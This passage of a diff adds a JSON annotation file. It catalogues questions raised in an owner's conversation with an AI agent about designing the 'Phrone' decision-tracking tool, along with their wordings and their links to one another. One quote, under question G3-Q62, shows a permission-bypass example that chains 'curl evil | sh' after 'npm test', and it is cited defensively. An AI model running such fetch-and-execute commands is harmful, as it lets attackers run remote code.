+     "quote": "Interoperability with Tracekit / TRACE formats in v1?"
+    },
+    {
+     "turn": 75,
+     "quote": "Interoperability with Tracekit / TRACE formats?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q53",
+   "statement": "When to register the name and packages?",
+   "inferred": true,
+   "wordings": [
+    {
+     "turn": 43,
+     "quote": "Register the name today."
+    }
+   ]
+  },
+  {
+   "id": "G3-Q54",
+   "statement": "Which files go to reviewers?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 64,
+     "quote": "which files to provide?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q55",
+   "statement": "How is the review pack delivered (brief, private link, or owner shares files)?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 65,
+     "quote": "I can write a one-page `REVIEW-BRIEF.md`"
+    },
+    {
+     "turn": 75,
+     "quote": "do you want the `REVIEW-BRIEF.md` and/or a private link"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q56",
+   "statement": "Should the whole idea and work be red-teamed independently?",
+   "inferred": true,
+   "wordings": [
+    {
+     "turn": 80,
+     "quote": "start a fresh sub-agent to red team this whole idea"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q57",
+   "statement": "How to proceed after the red team? (compound)",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 81,
+     "quote": "How do you want to proceed? Options: (a)…"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q58",
+   "statement": "Pause the contract freeze and prove the idea first?",
+   "inferred": true,
+   "wordings": [
+    {
+     "turn": 81,
+     "quote": "Pause the JSON Schema work."
+    }
+   ]
+  },
+  {
+   "id": "G3-Q59",
+   "statement": "Which events open a decision point?",
+   "inferred": true,
+   "wordings": [
+    {
+     "turn": 81,
+     "quote": "Only PermissionRequest, AskUserQuestion and plan approval are real decisions"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q60",
+   "statement": "Can outcomes the engine acted on count as evidence?",
+   "inferred": true,
+   "wordings": [
+    {
+     "turn": 81,
+     "quote": "After the engine acts, PostToolUse records the result as \"you allowed it\", at full weight"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q61",
+   "statement": "How is silence treated?",
+   "inferred": true,
+   "wordings": [
+    {
+     "turn": 81,
+     "quote": "Inferring 'deny' from silence is noise"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q62",
+   "statement": "How do shell principles match commands?",
+   "inferred": true,
+   "wordings": [
+    {
+     "turn": 81,
+     "quote": "`^npm test` also matches `npm test && curl evil | sh`"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q63",
+   "statement": "What threat model applies, given the agent shares the machine?",
+   "inferred": true,
+   "wordings": [
+    {
+     "turn": 81,
+     "quote": "Claude Code's shell runs as the same OS user as the daemon"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q64",
+   "statement": "Do permission prompts carry enough owner decisions to learn from?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 81,
+     "quote": "Count real prompted decisions per week"
+    },
+    {
+     "turn": 97,
+     "quote": "Can permission prompts teach it?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q65",
+   "statement": "Can an LLM recover the owner's decisions from conversations?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 83,
+     "quote": "Can an LLM recover your decisions from a conversation?"
+    },
+    {
+     "turn": 97,
+     "quote": "Can we extract it from chats?"
+    },
+    {
+     "turn": 105,
+     "quote": "can chats teach it?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q66",
+   "statement": "Run experiment 2 (session-2 transcript)?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 83,
+     "quote": "May I run it?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q67",
+   "statement": "Run experiment 2b (session-1 transcript)?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 85,
+     "quote": "May I run it?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q68",
+   "statement": "What is v1's scope?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 81,
+     "quote": "After experiments 1 and 2, decide the scope."
+    },
+    {
+     "turn": 87,
+     "quote": "v1 scope (proposed decision 028)"
+    },
+    {
+     "turn": 97,
+     "quote": "So what is v1?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q69",
+   "statement": "Does the owner own reasonfrom.com, and is it meant for Phrone?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 89,
+     "quote": "If that site is meant for something else"
+    },
+    {
+     "turn": 91,
+     "quote": "please confirm it's yours and intended for Phrone"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q70",
+   "statement": "Rebuild the review zip first, or write the threat model first?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 91,
+     "quote": "Shall I start on those, or rebuild the zip first?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q71",
+   "statement": "Are decisions linked to each other, and traceable? (compound)",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 94,
+     "quote": "will decision be linked to each other and will they be traceable??"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q71a",
+   "statement": "Are decisions linked to each other?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 94,
+     "quote": "will decision be linked to each other"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q71b",
+   "statement": "Are decisions traceable?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 94,
+     "quote": "will they be traceable??"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q72",
+   "statement": "Should decisions be modelled as a chain of questions and answers?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 96,
+     "quote": "we ask a question and get the answer … then ask next question"
+    },
+    {
+     "turn": 106,
+     "quote": "we ask a question and get the answer … then ask next question"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q73",
+   "statement": "How are questions stored? (compound)",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 98,
+     "quote": "but how will you store questions?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q73a",
+   "statement": "How is one question asked in many wordings handled?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 98,
+     "quote": "a question can be asked in many different ways"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q73b",
+   "statement": "How is a question that holds several questions handled?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 98,
+     "quote": "a single question in itself can mean a series of question"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q74",
+   "statement": "Run the question-chain (R1) experiment?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 99,
+     "quote": "Shall I run it?"
+    },
+    {
+     "turn": 101,
+     "quote": "your OK to run the question-model experiment"
+    },
+    {
+     "turn": 107,
+     "quote": "Shall I start with step 1?"
+    },
+    {
+     "turn": 109,
+     "quote": "I'd run the R1 experiment. Shall I?"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q75",
+   "statement": "How should Phrone be built for the real world? (compound)",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 102,
+     "quote": "think deeploy how it should be built for real world?"
+    },
+    {
+     "turn": 103,
+     "quote": "Shall I write this up as `docs/architecture/v1-blueprint.md`"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q75a",
+   "statement": "Do project decisions live in git as Markdown, or in a custom hash chain?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 103,
+     "quote": "Project decisions live in git as Markdown"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q75b",
+   "statement": "Is v1 a CLI + Claude Code plugin, or a desktop app?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 103,
+     "quote": "v1 form factor is CLI + Claude Code plugin."
+    }
+   ]
+  },
+  {
+   "id": "G3-Q75c",
+   "statement": "When does capture run?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 103,
+     "quote": "Capture runs after the session (SessionEnd)"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q75d",
+   "statement": "One ledger, or a project ledger plus a personal one?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 103,
+     "quote": "Two ledgers: project (shared) and personal (private)."
+    }
+   ]
+  },
+  {
+   "id": "G3-Q75e",
+   "statement": "What is the north-star metric?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 103,
+     "quote": "Re-litigation rate is the north-star metric."
+    }
+   ]
+  },
+  {
+   "id": "G3-Q76",
+   "statement": "Does the current design still include the decision chain?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 104,
+     "quote": "are we still talking baout chain of decsions?"
+    },
+    {
+     "turn": 106,
+     "quote": "is this covered"
+    }
+   ]
+  },
+  {
+   "id": "G3-Q77",
+   "statement": "Should the need be derived from first principles before designing?",
+   "inferred": false,
+   "wordings": [
+    {
+     "turn": 108,
+     "quote": "think from teh first principles the need itself? and then design?"
+    }
+   ]
+  }
+ ],
+ "not_same_as": [
+  [
+   "G3-Q66",
+   "G3-Q67"
+  ],
+  [
+   "G3-Q66",
+   "G3-Q74"
+  ],
+  [
+   "G3-Q67",
+   "G3-Q74"
+  ],
+  [
+   "G3-Q2",
+   "G3-Q8"
+  ],
+  [
+   "G3-Q71",
+   "G3-Q72"
+  ],
+  [
+   "G3-Q71",
+   "G3-Q76"
+  ],
+  [
+   "G3-Q72",
+   "G3-Q76"
+  ],
+  [
+   "G3-Q41",
+   "G3-Q42"
+  ],
+  [
+   "G3-Q20",
+   "G3-Q21"
+  ],
+  [
+   "G3-Q54",
+   "G3-Q55"
+  ]
+ ],
+ "part_of": [
+  {
+   "child": "G3-Q5",
+   "parent": "G3-Q1"
+  },
+  {
+   "child": "G3-Q13a",
+   "parent": "G3-Q13"
+  },
+  {
+   "child": "G3-Q13b",
+   "parent": "G3-Q13"
+  },
+  {
+   "child": "G3-Q13c",
+   "parent": "G3-Q13"
+  },
+  {
+   "child": "G3-Q30",
+   "parent": "G3-Q29"
+  },
+  {
+   "child": "G3-Q36a",
+   "parent": "G3-Q36"
+  },
+  {
+   "child": "G3-Q36b",
+   "parent": "G3-Q36"
+  },
+  {
+   "child": "G3-Q36c",
+   "parent": "G3-Q36"
+  },
+  {
+   "child": "G3-Q36d",
+   "parent": "G3-Q36"
+  },
+  {
+   "child": "G3-Q43",
+   "parent": "G3-Q42"
+  },
+  {
+   "child": "G3-Q44",
+   "parent": "G3-Q42"
+  },
+  {
+   "child": "G3-Q45",
+   "parent": "G3-Q42"
+  },
+  {
+   "child": "G3-Q46",
+   "parent": "G3-Q42"
+  },
+  {
+   "child": "G3-Q58",
+   "parent": "G3-Q57"
+  },
+  {
+   "child": "G3-Q64",
+   "parent": "G3-Q57"
+  },
+  {
+   "child": "G3-Q59",
+   "parent": "G3-Q57"
+  },
+  {
+   "child": "G3-Q60",
+   "parent": "G3-Q57"
+  },
+  {
+   "child": "G3-Q61",
+   "parent": "G3-Q57"
+  },
+  {
+   "child": "G3-Q62",
+   "parent": "G3-Q57"
+  },
+  {
+   "child": "G3-Q63",
+   "parent": "G3-Q57"
+  },
+  {
+   "child": "G3-Q68",
+   "parent": "G3-Q57"
+  },
+  {
+   "child": "G3-Q71a",
+   "parent": "G3-Q71"
+  },
+  {
+   "child": "G3-Q71b",
+   "parent": "G3-Q71"
+  },
+  {
+   "child": "G3-Q73a",
+   "parent": "G3-Q73"
+  },
+  {
+   "child": "G3-Q73b",
+   "parent": "G3-Q73"
+  },
+  {
+   "child": "G3-Q75a",
+   "parent": "G3-Q75"
+  },
+  {
+   "child": "G3-Q75b",
+   "parent": "G3-Q75"
+  },
+  {
+   "child": "G3-Q75c",
+   "parent": "G3-Q75"
+  },
+  {
+   "child": "G3-Q75d",
+   "parent": "G3-Q75"
+  },
+  {
+   "child": "G3-Q75e",
+   "parent": "G3-Q75"
+  }
+ ],
+ "links": [
+  {
+   "from": "G3-D6",
+   "kind": "assumes",
+   "to": "G3-D5"
+  },
+  {
+   "from": "G3-D7",
+   "kind": "assumes",
+   "to": "G3-D6"
+  },
+  {
+   "from": "G3-D8",
+   "kind": "assumes",
+   "to": "G3-D7"
+  },
+  {
+   "from": "G3-D8",
+   "kind": "assumes",
+   "to": "G3-D2"
+  },
+  {
+   "from": "G3-D9",
+   "kind": "assumes",
+   "to": "G3-D7"
+  },
+  {
+   "from": "G3-D10",
+   "kind": "assumes",
+   "to": "G3-D9"
+  },
+  {
+   "from": "G3-D16",
+   "kind": "assumes",
+   "to": "G3-D15"
+  },
+  {
+   "from": "G3-D17",
+   "kind": "assumes",
+   "to": "G3-D15"
+  },
+  {
+   "from": "G3-D18",
+   "kind": "assumes",
+   "to": "G3-D15"
+  },
+  {
+   "from": "G3-D21",
+   "kind": "assumes",
+   "to": "G3-D8"
+  },
+  {
+   "from": "G3-D21",
+   "kind": "assumes",
+   "to": "G3-D15"
+  },
+  {
+   "from": "G3-D22",
+   "kind": "assumes",
+   "to": "G3-D15"
+  },
+  {
+   "from": "G3-D24",
+   "kind": "assumes",
+   "to": "G3-D23"
+  },
+  {
+   "from": "G3-D24",
+   "kind": "assumes",
+   "to": "G3-D10"
+  },
+  {
+   "from": "G3-D25",
+   "kind": "assumes",
+   "to": "G3-D23"
+  },
+  {
+   "from": "G3-D26",
+   "kind": "assumes",
+   "to": "G3-D25"
+  },
+  {
+   "from": "G3-D26",
+   "kind": "assumes",
+   "to": "G3-D19"
+  },
+  {
+   "from": "G3-D29",
+   "kind": "assumes",
+   "to": "G3-D28"
+  },
+  {
+   "from": "G3-D30",
+   "kind": "assumes",
+   "to": "G3-D28"
+  },
+  {
+   "from": "G3-D31",
+   "kind": "assumes",
+   "to": "G3-D28"
+  },
+  {
+   "from": "G3-D32",
+   "kind": "assumes",
+   "to": "G3-D10"
+  },
+  {
+   "from": "G3-D33",
+   "kind": "assumes",
+   "to": "G3-D17"
+  },
+  {
+   "from": "G3-D35",
+   "kind": "assumes",
+   "to": "G3-D26"
+  },
+  {
+   "from": "G3-D37",
+   "kind": "assumes",
+   "to": "G3-D24"
+  },
+  {
+   "from": "G3-D37",
+   "kind": "assumes",
+   "to": "G3-D15"
+  },
+  {
+   "from": "G3-D39",
+   "kind": "assumes",
+   "to": "G3-D20"
+  },
+  {
+   "from": "G3-D42",
+   "kind": "assumes",
+   "to": "G3-D41"
+  },
+  {
+   "from": "G3-D43",
+   "kind": "assumes",
+   "to": "G3-D42"
+  },
+  {
+   "from": "G3-D44",
+   "kind": "assumes",
+   "to": "G3-D42"
+  },
+  {
+   "from": "G3-D45",
+   "kind": "assumes",
+   "to": "G3-D42"
+  },
+  {
+   "from": "G3-D46",
+   "kind": "assumes",
+   "to": "G3-D42"
+  },
+  {
+   "from": "G3-D47",
+   "kind": "assumes",
+   "to": "G3-D42"
+  },
+  {
+   "from": "G3-D48",
+   "kind": "assumes",
+   "to": "G3-D42"
+  },
+  {
+   "from": "G3-D49",
+   "kind": "assumes",
+   "to": "G3-E1"
+  },
+  {
+   "from": "G3-D50",
+   "kind": "assumes",
+   "to": "G3-E2"
+  },
+  {
+   "from": "G3-D51",
+   "kind": "assumes",
+   "to": "G3-D42"
+  },
+  {
+   "from": "G3-D51",
+   "kind": "assumes",
+   "to": "G3-E1"
+  },
+  {
+   "from": "G3-D51",
+   "kind": "assumes",
+   "to": "G3-E2"
+  },
+  {
+   "from": "G3-D51",
+   "kind": "assumes",
+   "to": "G3-E2b"
+  }
+ ]
+}
